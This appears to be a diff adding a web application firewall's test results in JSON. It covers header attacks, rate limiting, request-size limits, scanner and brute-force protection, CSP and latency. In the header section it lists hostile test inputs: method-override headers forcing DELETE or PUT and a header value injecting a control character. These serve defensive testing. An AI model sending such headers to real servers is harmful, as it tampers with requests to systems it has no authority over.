+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "fish & chips",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "fish & chips",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "cat food; dog food",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "cat food; dog food",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "salt | pepper",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "salt | pepper",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "ping pong table",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "ping pong table",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
+   "key": "suspicious_headers",
+   "title": "Suspicious Header Detection",
+   "rule": "HEADER-001",
+   "attacks_total": 4,
+   "blocked_on": 4,
+   "passed_off": 3,
+   "monitor_passed_and_logged": 3,
+   "benign_total": 3,
+   "false_positives_on": 0,
+   "missed": [],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "X-HTTP-Method-Override: 'DELETE'",
+     "vector": "header",
+     "status": 403,
+     "rules": [
+      "HEADER-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "X-Method-Override: 'PUT'",
+     "vector": "header",
+     "status": 403,
+     "rules": [
+      "HEADER-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "X-HTTP-Method: 'DELETE'",
+     "vector": "header",
+     "status": 403,
+     "rules": [
+      "HEADER-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "X-Note: 'ok\\x01injected'",
+     "vector": "header",
+     "status": 400,
+     "rules": [
+      "HTTP-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "User-Agent: 'Mozilla/5.0 (Windows NT 10.0)'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Accept-Language: 'ru-RU,ru;q=0.9'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Referer: 'https://chillibek.online/'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "X-HTTP-Method-Override: 'DELETE'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "X-Method-Override: 'PUT'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "X-HTTP-Method: 'DELETE'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "X-Note: 'ok\\x01injected'",
+     "vector": "header",
+     "status": 400,
+     "rules": [
+      "HTTP-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "User-Agent: 'Mozilla/5.0 (Windows NT 10.0)'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Accept-Language: 'ru-RU,ru;q=0.9'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Referer: 'https://chillibek.online/'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "X-HTTP-Method-Override: 'DELETE'",
+     "vector": "header",
+     "status": 200,
+     "rules": [
+      "HEADER-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "X-Method-Override: 'PUT'",
+     "vector": "header",
+     "status": 200,
+     "rules": [
+      "HEADER-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "X-HTTP-Method: 'DELETE'",
+     "vector": "header",
+     "status": 200,
+     "rules": [
+      "HEADER-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "X-Note: 'ok\\x01injected'",
+     "vector": "header",
+     "status": 400,
+     "rules": [
+      "HTTP-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "User-Agent: 'Mozilla/5.0 (Windows NT 10.0)'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Accept-Language: 'ru-RU,ru;q=0.9'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Referer: 'https://chillibek.online/'",
+     "vector": "header",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
+   "key": "rate_limiting",
+   "title": "Global and Route Rate Limiting",
+   "rule": "RATE-001",
+   "on_route_100_requests": {
+    "ok": 90,
+    "limited_429": 10,
+    "first_429_at": 91
+   },
+   "on_global_130_mixed": {
+    "limited_429": 10,
+    "first_429_at": 121
+   },
+   "other_client_after_limit": 200,
+   "off_route_100_requests": {
+    "ok": 100,
+    "limited_429": 0
+   },
+   "monitor_100_requests": {
+    "ok": 100,
+    "logged_rate_events": 10
+   },
+   "custom_limit_10_per_route": {
+    "first_429_at": 11
+   },
+   "works": true
+  },
+  {
+   "key": "request_size",
+   "title": "Request Size Protection",
+   "rule": "SIZE-001",
+   "on_1_1mb": {
+    "status": 413,
+    "rules": [
+     "SIZE-001"
+    ],
+    "decision": "blocked",
+    "logged": true
+   },
+   "on_small": {
+    "status": 200,
+    "rules": [],
+    "decision": "allowed",
+    "logged": true
+   },
+   "on_limit_2kb_send_4kb": {
+    "status": 413,
+    "rules": [
+     "SIZE-001"
+    ],
+    "decision": "blocked",
+    "logged": true
+   },
+   "on_limit_2kb_send_small": {
+    "status": 200,
+    "rules": [],
+    "decision": "allowed",
+    "logged": true
+   },
+   "off_1_1mb": {
+    "status": 413,
+    "rules": [],
+    "decision": "allowed",
+    "logged": true
+   },
+   "monitor_4kb": {
+    "status": 400,
+    "rules": [
+     "SIZE-001"
+    ],
+    "decision": "detected",
+    "logged": true
+   },
+   "works": true
+  },
+  {
+   "key": "bot_detection",
+   "title": "Scanner Behavior Protection",
+   "rule": "BOT-001",
+   "on_15_unknown_paths": [
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    429,
+    429,
+    429
+   ],
+   "on_real_page_after_scan_same_ip": 429,
+   "on_other_client": 200,
+   "off_15_unknown_paths": [
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404,
+    404
+   ],
+   "works": true
+  },
+  {
+   "key": "event_logging",
+   "title": "Security Event Logging",
+   "rule": "-",
+   "on_attack_logged": true,
+   "off_attack_status": 403,
+   "off_attack_logged": false,
+   "audit_rows_still_recorded": 108,
+   "works": true
+  },
+  {
+   "key": "csp",
+   "title": "Content Security Policy",
+   "rule": "-",
+   "on_header": "default-src 'none'; script-src-attr 'none'; style-src-attr 'none'; script-src 'self'; style-src 'self'; img-src 'self' https://images.unsplash.com data:; connect-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'; require-trusted-types-for 'script'; trusted-types 'none'; report-uri /csp-report",
+   "report_only_header_present": true,
+   "off_header_present": false,
+   "works": true
+  },
+  {
+   "key": "mode",
+   "title": "Enforcement Mode (Block / Monitor / Disabled)",
+   "rule": "-",
+   "block": {
+    "status": 403,
+    "rules": [
+     "XSS-001"
+    ],
+    "decision": "blocked",
+    "logged": true
+   },
+   "monitor": {
+    "status": 200,
+    "rules": [
+     "XSS-001"
+    ],
+    "decision": "detected",
+    "logged": true
+   },
+   "disabled": {
+    "status": 200,
+    "rules": [],
+    "decision": "allowed",
+    "logged": true
+   },
+   "works": true
+  },
+  {
+   "key": "brute_force",
+   "title": "Login Abuse Protection",
+   "rule": "AUTH-001",
+   "on_6_wrong_same_account": [
+    401,
+    401,
+    401,
+    401,
+    401,
+    429
+   ],
+   "on_correct_password_while_locked": 429,
+   "on_22_wrong_different_accounts_one_ip": {
+    "first_429_at": 21,
+    "statuses": [
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     401,
+     429,
+     429
+    ]
+   },
+   "off_staging_8_wrong": [
+    401,
+    401,
+    401,
+    401,
+    401,
+    401,
+    401,
+    401
+   ],
+   "production_try_disable": 422,
+   "production_menu_after_disable_attempt": 200,
+   "production_monitor_mode_6_wrong": [
+    401,
+    401,
+    401,
+    401,
+    401,
+    429
+   ],
+   "works": true
+  }
+ ],
+ "latency": {
+  "all_on_median_ms": 104.39,
+  "all_on_p95_ms": 125.02,
+  "disabled_median_ms": 62.82,
+  "disabled_p95_ms": 72.57
+ }
+}
